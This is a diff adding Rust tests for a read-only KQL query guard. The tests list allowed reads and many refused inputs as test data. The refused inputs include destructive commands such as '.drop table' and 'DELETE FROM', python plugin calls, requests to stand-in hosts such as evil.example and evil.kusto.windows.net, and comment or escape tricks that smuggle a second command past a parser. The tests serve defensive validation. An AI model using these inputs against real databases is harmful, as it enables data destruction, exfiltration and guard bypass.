@@ -554,15 +554,8 @@ fn each_language_is_checked_by_its_own_classifier() {
 /// says, so nothing ever runs unchecked. (D-032, D-035)
 #[test]
 fn languages_without_a_classifier_are_refused() {
-    for (language, text) in [
-        (QueryLanguage::Kql, "people | take 10"),
-        (QueryLanguage::Firestore, "{\"collection\": \"people\"}"),
-    ] {
-        assert!(
-            !classify_in(language, text).allowed_read_only(),
-            "{language:?} allowed: {text}"
-        );
-    }
+    let verdict = classify_in(QueryLanguage::Firestore, "{\"collection\": \"people\"}");
+    assert!(!verdict.allowed_read_only(), "Firestore allowed: {verdict:?}");
 }
 
 // ---------------------------------------------------------------------------
@@ -1440,5 +1433,335 @@ fn partiql_refuses_text_that_could_be_read_two_ways() {
     ] {
         let verdict = partiql(text);
         assert!(!verdict.allowed_read_only(), "{text:?}: {verdict:?}");
+    }
+}
+
+// ---------------------------------------------------------------------------
+// KQL (Azure Data Explorer and Fabric Eventhouse, DB-024). A request runs
+// `let` statements and then one tabular expression. Control commands other
+// than a few `.show` reads, statements that change the request, plugins that
+// run code or reach other services, outside data, and text the server could
+// split differently are refused.
+// ---------------------------------------------------------------------------
+
+fn kql(text: &str) -> gridpnt::guard::Verdict {
+    classify_in(QueryLanguage::Kql, text)
+}
+
+#[test]
+fn kql_reads_are_allowed() {
+    for text in [
+        "StormEvents",
+        "StormEvents | take 10",
+        "StormEvents | where State == 'TEXAS' and DamageProperty > 0 | summarize count() by EventType | order by count_ desc | take 5",
+        "['My Table'] | project ['a b'], c | take 1",
+        r#"["we\"ird"] | count"#,
+        "let threshold = 100;\nT | where x > threshold",
+        "let f = (n:long) { T | take n };\nf(5)",
+        "let v = view () { T | where a == 1 };\nv | take 1",
+        "let t = toscalar(T | count);\nprint t",
+        "let a = 1; let b = 2; print a + b;",
+        r#"print x = 1, y = 'a;b', z = "c|d""#,
+        r"print s = @'C:\temp\x', t = h'secret', u = H@'x' 'y'",
+        "print m = ```multi\nline ; | evaluate python() .drop table T```",
+        r"print 'it\'s', 'a\\', 'tab\t', 'nl\n', '\u00e9\x41\101', 'é'",
+        r#"print "say \"hi\"""#,
+        // The backslash escapes the quote, so all of this is one string.
+        r"print 'a\' | evaluate python(typeof(*), '') //'",
+        // In a verbatim string a doubled quote is the escape.
+        "print @'a'' | evaluate python(typeof(*), '') //'",
+        "range x from 1 to 10 step 1",
+        "datatable(a:long, b:string) [1, 'x', 2, 'y'] | where a > 1",
+        "union T1, (T2 | take 1) | count",
+        "union withsource=Source T* | take 1",
+        "T | join kind=inner (T2 | where c > 1) on $left.a == $right.b",
+        "T | lookup (Dim) on key",
+        "T | mv-expand tags | project-away raw | project-rename n = name | project-keep a, b | project-reorder b",
+        "T | extend d = datetime(2020-01-01 10:00), s = timespan(1.02:03:04), g = guid(74be27de-1e4e-49d9-b579-fe0b331d3642)",
+        "T | where Name has_any ('a', 'b') and Name !contains 'x' and Name =~ 'y' and Name in~ ('z') and Name !in~ ('w')",
+        r"T | where Text matches regex @'\d+' and Text != 'x'",
+        "T | parse Message with 'a' x:long 'b' * | parse-where kind=regex Text with 'x' y",
+        "T | parse-kv Data as (a:string) with (pair_delimiter=';', kv_delimiter='=')",
+        "T | summarize arg_max(Timestamp, *) by Key | top 10 by Timestamp desc nulls last",
+        "T | make-series n = count() on Timestamp from datetime(2020-01-01) to datetime(2020-02-01) step 1d by Key",
+        "T | top-nested 3 of a by count(), top-nested 2 of b by count()",
+        "T | sample 10 | sample-distinct 5 of a | serialize rn = row_number() | getschema",
+        "T | evaluate bag_unpack(Properties)",
+        "T | evaluate hint.distribution = per_node pivot(Key, count())",
+        "T | evaluate autocluster() | evaluate narrow()",
+        "T | render timechart with (title='a | b')",
+        "T | as hint.materialized=true X | where x > 1",
+        "T | invoke MyFunction(1)",
+        "T | partition hint.strategy=native by Key ( top 1 by Timestamp )",
+        "T | mv-apply v = Values to typeof(long) on (summarize sum(v))",
+        "T | scan with (step s1: Event == 'a';)",
+        "T | make-graph src --> dst with Nodes on id | graph-match (a)-[e]->(b) project a.id, b.id",
+        r#"search "error" | take 5"#,
+        "search in (T1, T2) Level == 'Error'",
+        "find in (T*) where Level == 'Error' project Message",
+        "database('Other').T | take 1",
+        "materialized_view('MV') | take 1",
+        "table('T') | count",
+        "T | where Timestamp > ago(1h) // a comment hides | evaluate python()",
+        "// leading comment\nT | take 1",
+        "T | take 1;",
+        "T\r\n| take 1",
+        "T\t| take 1",
+        "T | where a - -1 > 0",
+        "T | where col == 'evaluate python() externaldata cluster(\"x\") .drop'",
+        "T | where ['evaluate'] == 1 and ['cluster'] == 2 | project ['set']",
+        "T | consume",
+        ".show databases",
+        ".show tables",
+        ".show table T schema as json",
+        ".show table ['My Table'] cslschema",
+        ".show materialized-views",
+        ".show functions",
+        "  .show tables  ",
+    ] {
+        let verdict = kql(text);
+        assert_eq!(
+            verdict.kind,
+            Kind::Read,
+            "\n  kql: {text}\n  reason: {}",
+            verdict.reason
+        );
+    }
+}
+
+/// Control commands change the database or the service; only a few `.show`
+/// reads may be typed, and each runs on its own.
+#[test]
+fn kql_control_commands_are_refused_except_a_few_shows() {
+    for text in [
+        ".drop table T",
+        ".alter table T (a:string)",
+        ".alter-merge table T (b:long)",
+        ".create table T (a:string)",
+        ".create-or-alter function f() { T }",
+        ".create-merge table T (a:string)",
+        ".rename table A to B",
+        ".add database db viewers ('aaduser=x@example.com')",
+        ".set T <| print 1",
+        ".append T <| T2",
+        ".set-or-append T <| T2",
+        ".set-or-replace T <| T2",
+        ".ingest into table T ('https://example.invalid/blob')",
+        ".ingest inline into table T <| 1,a",
+        ".delete table T records <| T | where a == 1",
+        ".purge table T records in database db <| where a == 1",
+        ".move extents all from table A to table B",
+        ".replace extents in table T <| T2",
+        ".clear table T data",
+        ".export to csv (h@'https://example.invalid/c') <| T",
+        ".execute database script <| .create table T (a:string)",
+        ".enable plugin python",
+        ".disable plugin pivot",
+        ".cancel query 'x'",
+        ".cancel operation 1",
+        ".show principal roles",
+        ".show queries",
+        ".show tables details",
+        ".show tables | where TableName == 'T'",
+        ".show table T",
+        ".show table T schema as json | take 1",
+        ".show tables; .drop table T",
+        ".show databases\n.drop table T",
+        ". show tables",
+        ".showtables",
+        "..show tables",
+        ".",
+        "print 1; .drop table T",
+        "let x = 1; .show tables",
+    ] {
+        assert!(!kql(text).allowed_read_only(), "allowed: {text:?}");
+    }
+}
+
+/// `set` changes request properties (the cap, the timeout, truncation);
+/// gridpnt sets those itself. Application statements and batches are refused.
+#[test]
+fn kql_statements_that_change_the_request_are_refused() {
+    for text in [
+        "set notruncation; T",
+        "set query_take_max_records=1000000; T | take 1",
+        "set request_readonly=false; T",
+        "alias database x = cluster('https://evil.kusto.windows.net').database('db'); x.T",
+        "declare query_parameters(n:long = 10); T | take n",
+        "declare pattern app = (applicationId:string)[eventType:string] { [\"a\"].[\"b\"] = { T }; }; app",
+        "restrict access to (T); T",
+        "T | take 1; T2 | take 1",
+        "let a = 1; print a; print a",
+        "T | take 1; let x = 1",
+        "let x = 1;",
+        "let f = () { set notruncation; T }; f()",
+        "let f = () { alias database x = database('y'); T }; f()",
+    ] {
+        assert!(!kql(text).allowed_read_only(), "allowed: {text:?}");
+    }
+}
+
+/// Plugins that run code, reach other services or a model, and data from
+/// outside the cluster are refused; harmless plugins are allowed by name.
+#[test]
+fn kql_plugins_and_outside_data_are_refused() {
+    for text in [
+        "T | evaluate python(typeof(*), 'result = df')",
+        "evaluate python(typeof(a:long), 'import os')",
+        "T | evaluate r(typeof(*), 'result <- df')",
+        "evaluate sql_request('Server=tcp:x.database.windows.net', 'DELETE FROM t')",
+        "evaluate http_request('https://evil.example/')",
+        "evaluate http_request_post('https://evil.example/', dynamic({}), 'data')",
+        "evaluate cosmosdb_sql_request('conn', 'SELECT * FROM c')",
+        "evaluate mysql_request('Server=x', 'DROP TABLE t')",
+        "evaluate postgresql_request('Host=x', 'DROP TABLE t')",
+        "evaluate azure_digital_twins_query_request('https://x', 'SELECT *')",
+        "evaluate infer_storage_schema(options)",
+        "T | evaluate ai_embeddings(text, 'https://openai.example/')",
+        "T | evaluate ai_chat_completion(prompt, 'https://openai.example/')",
+        "T | evaluate preview(10)",
+        "T | evaluate hint.distribution = single python(typeof(*), '')",
+        "T | evaluate ['python'](typeof(*), '')",
+        "T | evaluate",
+        "T | evaluate pivot",
+        "T | evaluate unknown_plugin()",
+        "T | EVALUATE PYTHON(typeof(*), '')",
+        "let f = () { evaluate http_request('https://evil.example/') }; f()",
+        "externaldata (a:string) ['https://evil.example/x.csv']",
+        "T | join (externaldata (a:string) ['https://x']) on a",
+        "external_table('ext') | take 1",
+        "T | union inline_external_table('x')",
+        "cluster('https://evil.kusto.windows.net').database('db').T",
+        "T | join (cluster('evil').database('d').T2) on k",
+        "union T, cluster('x').database('y').T",
+        "let g = entity_group [database('a'), database('b')]; T",
+        "macro-expand entity_group [database('a')] as X (X.T | count)",
+        "T | fork (take 1) (take 2)",
+        "T | facet by a, b",
+        "T | __executeAndCache",
+        "T | project-by-names 'a'",
+        "T | partitioned-by k (take 1)",
+        "T | unknown_operator x",
+        "T | ['where'] x > 1",
+        "T | ",
+        "T || take 1",
+        "| take 1",
+        "['cluster']('x').database('y').T",
+        "T | extend x = ['python'](1)",
+        "__contextual_datatable(a:long) [1]",
+    ] {
+        assert!(!kql(text).allowed_read_only(), "allowed: {text:?}");
+    }
+}
+
+/// SQL and other languages are not KQL, and a query must start like one.
+#[test]
+fn kql_queries_start_with_a_table_a_call_or_a_source_command() {
+    for text in [
+        "DELETE FROM people",
+        "DROP TABLE people",
+        "INSERT INTO people VALUES (99)",
+        "WITH x AS (SELECT 1) DELETE FROM people",
+        "SELECT 1; DELETE FROM people",
+        "SELECT * FROM T",
+        "SELECT 1",
+        "MATCH (n) RETURN n",
+        "GET key",
+        "T take 10",
+        "explain SELECT * FROM T",
+    ] {
+        assert!(!kql(text).allowed_read_only(), "allowed: {text:?}");
+    }
+    for (language, text) in [
+        (QueryLanguage::Sql, "people | take 10"),
+        (QueryLanguage::Cypher, "people | take 10"),
+        (QueryLanguage::EsQl, "people | take 10"),
+    ] {
+        assert!(
+            !classify_in(language, text).allowed_read_only(),
+            "{language:?} allowed: {text}"
+        );
+    }
+}
+
+/// Text that the server could split into tokens differently from the guard.
+#[test]
+fn kql_text_read_differently_is_refused() {
+    for text in [
+        "T // comment\u{2028}| evaluate python(typeof(*), '')",
+        "T // comment\u{2029}| take 1",
+        "T // comment\u{85}| take 1",
+        "T // comment\r| evaluate python(typeof(*), '')",
+        "T\r| take 1",
+        "T | where a == 'line\nbreak'",
+        "T | where a == \"line\rbreak\"",
+        r"T | where a == 'bad \q escape'",
+        r"print x = 'a\u00g0'",
+        "T | where a == 'unterminated",
+        "T | where a == @'unterminated",
+        "print ```unterminated",
+        "print ~~~alt ; .drop table T~~~",
+        "print `x`",
+        "#connect cluster('evil').database('db')\nT",
+        "T | where a == 1 #crp notruncation",
+        "--\nSELECT * FROM T",
+        "-- comment\nT | take 1",
+        "T /* comment */ | take 1",
+        "T |\u{a0}take 1",
+        "T\u{3000}| take 1",
+        "T | take 1\u{0}",
+        "T | take 1 \u{1b}[2J",
+        "T | where a == '\u{7}'",
+        "T | where a == 1)",
+        "T | where (a == 1",
+        "T | where a in (1, 2]",
+        "T | where a == 1 }",
+        "print x = datetime(') | evaluate python(typeof(*), ''); //')",
+        "print x = DateTime(\") | evaluate python(typeof(*), '')//\")",
+        "print x = guid(1\n) | take 1",
+        "print x = timespan(1d",
+        "T | where Größe > 1",
+        "T | where a == 'x' @ 'y'",
+        "T | where a ? 1 : 2",
+        "T | where a & b",
+        r"T | extend a = b \ c",
+        "print x = 'a' 'b\n'",
+        // Verbatim: the backslash is literal, so the string ends early and
+        // the pipe that follows is real.
+        r#"print @"verbatim \" | evaluate python(typeof(*), '') //""#,
+        "T | where a ~ 'x'",
+        "T | where a ^ 1",
+    ] {
+        assert!(!kql(text).allowed_read_only(), "allowed: {text:?}");
+    }
+}
+
+/// The kind says what a refused input would have done, for the audit log.
+#[test]
+fn kql_kinds_name_what_a_command_would_do() {
+    for (text, kind) in [
+        ("", Kind::Empty),
+        ("// only a comment", Kind::Empty),
+        (" ; ", Kind::Empty),
+        (".drop table T", Kind::Ddl),
+        (".create table T (a:string)", Kind::Ddl),
+        (".alter-merge table T (b:long)", Kind::Ddl),
+        (".clear table T data", Kind::Write),
+        (".move extents all from table A to table B", Kind::Write),
+        (".set T <| print 1", Kind::Write),
+        (".set-or-append T <| T2", Kind::Write),
+        (".cancel query 'x'", Kind::Session),
+        (".export to csv (h@'https://example.invalid/c') <| T", Kind::Session),
+        ("set notruncation; T", Kind::Session),
+        ("T | evaluate python(typeof(*), '')", Kind::Session),
+        ("externaldata (a:string) ['https://x']", Kind::Session),
+        ("cluster('x').database('y').T", Kind::Session),
+        ("T | take 1; T | take 2", Kind::Multiple),
+        ("T | fork (take 1) (take 2)", Kind::Multiple),
+        (".show queries", Kind::Unknown),
+        ("DELETE FROM people", Kind::Unknown),
+    ] {
+        let verdict = kql(text);
+        assert_eq!(verdict.kind, kind, "\n  kql: {text:?}\n  reason: {}", verdict.reason);
     }
 }
